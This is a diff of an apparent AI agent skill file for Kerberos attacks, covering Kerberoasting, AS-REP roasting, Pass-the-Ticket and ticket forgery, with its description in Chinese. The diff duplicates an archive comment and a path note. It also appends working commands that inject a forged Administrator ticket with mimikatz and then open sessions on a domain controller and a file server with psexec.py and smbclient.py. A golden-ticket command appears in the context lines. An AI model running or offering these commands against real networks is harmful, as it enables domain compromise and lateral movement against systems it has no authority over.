@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/kerberos-attack/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/kerberos-attack/SKILL.md on 2026-10-21 -->
+
 ---
 name: kerberos-attack
 description: >-
@@ -7,6 +9,9 @@ description: >-
  Pass-the-Ticket、Silver Ticket 伪造。用户提到 Kerberoast/AS-REP/Kerberos票据/SPN 时使用。
 version: 1.0.0
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/kerberos-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/kerberos-attack/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/kerberos-attack`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/kerberos-attack/…')`，不要相对 `references/legacy/` 解析。
 
@@ -172,3 +177,10 @@ kerberos::golden /user:Administrator /domain:CORP.LOCAL /sid:S-1-5-21-xxx \
 ## 真源
 
 - 工具：`python3 tools/ops/ad_surface_check.py --help`
+
+## 壳层新增（2026-11-21 同步）
+
+.\mimikatz.exe "kerberos::ptt Administrator@krbtgt-CORP.LOCAL.kirbi" "exit"
+psexec.py -k -no-pass CORP.LOCAL/Administrator@DC01.CORP.LOCAL
+smbclient.py -k CORP.LOCAL/Administrator@DC01.CORP.LOCAL
+smbclient.py -k -no-pass CORP.LOCAL/Administrator@fileserver.CORP.LOCAL
